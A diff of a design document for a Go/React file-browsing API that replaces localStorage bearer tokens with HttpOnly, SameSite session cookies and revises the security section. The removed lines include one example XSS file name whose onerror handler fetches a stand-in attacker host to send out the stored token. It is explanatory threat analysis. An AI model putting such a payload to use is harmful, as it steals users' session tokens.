@@ -120,11 +120,11 @@ However, the application must decode it properly to process the logic
 #### **Path: /api/login**
 http method: POST
 
-This API expects username and password string. Upon receiving the request, it will hash the password, check it against the map between username and hashed password in memory.
-If the hashed password matches, the API will generate a token and associate that token to the username and save it into memory. This Token will be returned to the api callers.
+This API expects username and password string. Upon receiving the request, the backend retrieves the stored hashed password and compares it with the provided password using bcrypt, check it against the map between username and hashed password in memory.
+If the hashed password matches, the API will create a session cookie and send it back using `SetCookie`. Browser will stores the cookie and sends it automatically in subsequent requests.
 ```go
 type LoginRequest struct {
-    Username string `json:"username,omitempty"`
+	Username string `json:"username,omitempty"`
 	Password string `json:"password,omitempty"`
 }
 ```
@@ -132,45 +132,41 @@ type LoginRequest struct {
 response schema:
 ```go
 type LoginResponse struct {
-    Token    string `json:"token,omitempty"`
     Username string `json:"username,omitempty"`
+    Message  string `json:"message,omitempty"`
 }
 ```
-success response code: 200 OK
-missing username or password: 400 Bad Request
-invalid credentials: 401 Unauthorized
+
+- 200 OK: success response code
+- 400 Bad Request: missing username or password
+- 401 Unauthorized: invalid credentials 
 
 ---
 #### **Path: /api/logout**
 http method: POST
-bearer: contains token
-This API will delete the token in memory and effectively end the session for this user.
-All subsequents api calls will require creating new session, which means the user will have to log in again.
 
-200: OK
-401: Unauthorized. Missing or invalid token
+The backend reads the session cookie, and finds the corresponding session in memory and deletes that session.
+It executes SetCookie to clear out the cookie in the browser
+
+- 204 No Content: logout successful
+- 401: Unauthorized. Missing or invalid/expired token
 
 ---
 #### **Path: /api/files/<directory-path>**
 http method: GET 
 
-This API accept the request that carry a token, which will be check against a user in memory.
-we set up a hash map to map the access token to the username. if the access token can be found in that hash map, it means the user exists and their credentials has been validate.
-After the `access token` is validated, the array of files and directories for the path will be retrieved and responded. 
-
-
+This API accepts a request authenticated via session cookie.
+Upon receiving the request, the backend reads the session id from the the request and look up the session in its memory (hash map)
+If the session exists and has not expired, this api service will proceed with retrieving the content of the requested directory and return them in an array. 
 Format:
 ```text
 https://localhost:8080/api/files/<directory-path>
-
 ```
 
 Example:
 ```text
 https://localhost:8080/api/files/web/src/test
 ```
-
-Bearer: contains token
 
 response schema:
 ```go
@@ -195,58 +191,51 @@ type DirectoryResponse struct {
 }
 
 ```
-directory returned successfully: 200 OK
-missing or invalid token: 401 Unauthorized
-valid token but path access not allowed: 403 Forbidden
-requested path does not exist: 404 Not Found
-malformed path parameter: 400 Bad Request
+- 200 OK: directory returned successfully
+- 400 Bad Request: malformed path parameter
+- 401 Unauthorized: missing or invalid token
+- 403 Forbidden: valid token but path access not allowed
+- 404 Not Found: requested path does not exist:
 
 
 ## Security
 - **TLS Version**: The backend API sets up and enforces TLS.  HTTP is not served; clients must use HTTPS explicitly.
- Currently, there are two version: 1.2 and 1.3 that Go will negogiate with the browser.
+ Currently, there are two version: 1.2 and 1.3 that Go will negotiate with the browser.
  For a quick comparison between the two version, the latter has lower latency, more modern cipher, more encryption for handshake.
- In this project, the minimum TLS version that we will go for is 1.3
-- **Directory Scope Control (Preventing Path Traversal) **:
+ In this project, the minimum TLS version that we will go for is 1.3. Clients that do not support TLS 1.3 will fail to connect
+- **Directory Scope Control (Preventing Path Traversal)**:
 To prevent the user to request for a path in the file system that is off the project directory. These measurement will be implemented:
   - Defining the baseDir (the root dir of the project)
   - Normalize the path provide by the user
   - Build the full path (baseDir + normalized path)
   - Resolve the full Path
   - Check whether the path leads out the base dir. Reject it if it is.
-- **Password hashing**: tentatively, the implementation will use bcrypt, which is based on Blowfish algorithm
-- **Authentication**: the tentative direction is session/token. For this project, we hard code the usernames and password for a number of users. 
-The password itself will be hashed and saved into memory. 
-  - When a users log in with their credentials (username/password), If the username/password match those in the backend, the backend api generate a token, and then associate it with the username and save it in memory.
-  - the token: random strings secured by cryptography. It is random, hard to guess.
-  ```token := base64.StdEncoding.EncodeToString(randomBytes(32))```
-  - This token will have a TTL (Time to Live)
-  - The api then respond to the caller (browser or curl caller). The browser then store it into local storage, in which the token will be persistent even in the event of the page being refreshed.
-  - In the subsequent request, the React front end and curl request will assign that token into the bearer and the api will check for it.
-    Upon logging out, this username/token will be deleted in memory.
-  - Regarding session expiry: in this design, token expired is effectively session expired. If an api request carries an expired token, 
-    the backend API will delete that token in memory and respond with code 401 to the caller
-    The browser, upon receive code 401, will delete the token in local storage. 
-    An approach is to have one short TTL `access token` (15 mins) and a longer TTL `refresh token` (8 hours). 
-    If the front end browser receives 401, it will automatically check if the `refresh token` is still valid and if so, send an refresh api call (e.g, /api/auth/refresh), which carries the `refresh token`, the backend will validate that refresh token and issue a new `access token`.
-    It goes without saying that when the refresh token itself is also expired, then user need to log out and log back in.
-    
-  **Design Choice:**
-  - In this design, the token is created by the backend API, and then received by the React front end and stored in localstorage.
-  The benefit of this design are: the token is deliberately loaded into the header bearer for each subsequent api call. Hence, it removes the threat of CSRF.
-  Also, the token is persistent in local storage. Thus, in the event of page refresh, the token would still be there.
-  - Trade off: since the token is stored in local storage, any JavaScript running in the page can read it. This is potentially an attack vector for XSS.
-  If we have a malicious file name `<img src=x onerror="fetch('https://bad-faith-actors.xxx?token='+localStorage.getItem('token'))">.txt`
-  Browser returns it as `{ "name": "<img src=...>" }`
-  - Frontend renders, and browser executes it. The token ends up getting stolen.
-  **However**, in our application, we do not enable the users to create/modify files. This attack vector is mitigated and the risk is reduced in this scoped project,.
-  In addition, regarding XSS from URL or filter input, React escapes special characters like < and > before loading them into the page.
-  Hence, the browser sees it as text to display, not code to run. This threat therefore is low risk.
+- **Password hashing**: the implementation will use bcrypt, which is based on Blowfish algorithm
+- **Authentication**: the approach is to use Session Cookies
+  - First, for this project, we set up a number of dummy users with hardcoded credentials (usernames/passwords). The password will be hashed and saved into memory.
+  - When a users log in with their credentials, If the username/ hashed password match the , the backend memory, we prepare a cookie to send back to the client. The cookie includes these attributes:
+    - Value: a randomly generated session ID (using UUID), which is unguessable. We are going to use the "github.com/google/uuid" library to generate one.
+    - MaxAge: cookie time to live (TTL) for the browser side
+    - HttpOnly: set to true, to ensure that JavaScript script can not read it with document.cookie
+    - Secure: configure cookie only sent over https
+    - SameSite: to mitigate CSRF risk.
+  - Notice: in addition to the MaxAge, which is for the browser to keep track of the cookie's TTL, we also set up a time of expiration for the backend server. 
+    As a step of the authentication, the backend will check if the session is still valid. 
+    Without this logic, the backend will have less control and will have to rely on the browser for expiration check, as a result expired sessions will pile up in memory. 
 
-- **CSRF**: This threat is prevented in this design. CSRF is a security vulnerability where the malicious actor manipulates the victim browser into making state changing action on a website where the victim has already been authenticated. 
-The attack vector is to exploit automatic browser authorization (e.g, with cookies).
-In this design, our authentication mechanism is based on the token being retrieved from local storage and then manually attached into the headers of the request. The attacker can not make the browser automatically do this. Therefore, the CSRF threat is prevented.
-- **Token phishing prevention**: all network traffic must be done with https. In addition, the `access tokens` are set up to be short live. Hence, if one them got compromised, the potential damage will be limited.
+- **CSRF**: this is a security vulnerability where the malicious actor manipulates the victim browser into making state changing action on a website where the victim has already been authenticated. 
+  - The attack vector is to exploit automatic browser authorization (e.g, with cookies). 
+  - The mitigation: In this design, The cookie is configured with `SameSite=Lax`, which prevents most cross site POST/PUT/DELETE requests from including cookies.
+
+- **XSS**: this is a threat where a malicious actor injects JavaScript into the application, which executes in the victim's browser. 
+  - The mitigation: the session cookie is configured with `HttpOnly`, which prevents JavaScript from accessing it via `document.cookie`. 
+  - This significantly reduces the risk of session token theft compared to storing tokens in localStorage
+
+- **Session Hijacking/Token phishing prevention**: the exploit where the malicious actors obtain a user's valid information and use it to impersonate said user. 
+  - The mitigation: in this design, with cookie is configured as `Secure`, the communication is transmitted over https. 
+  - Also, The session cookie is configured to be HttpOnly, preventing JavaScript to access it. 
+  - In addition, The session and cookie themselves have expiration time, which limit the damage if they are compromised.
+  
     
 ## Privacy
 Assuming that privacy here means the data privacy for user, it is ot applicable for the scope of this project
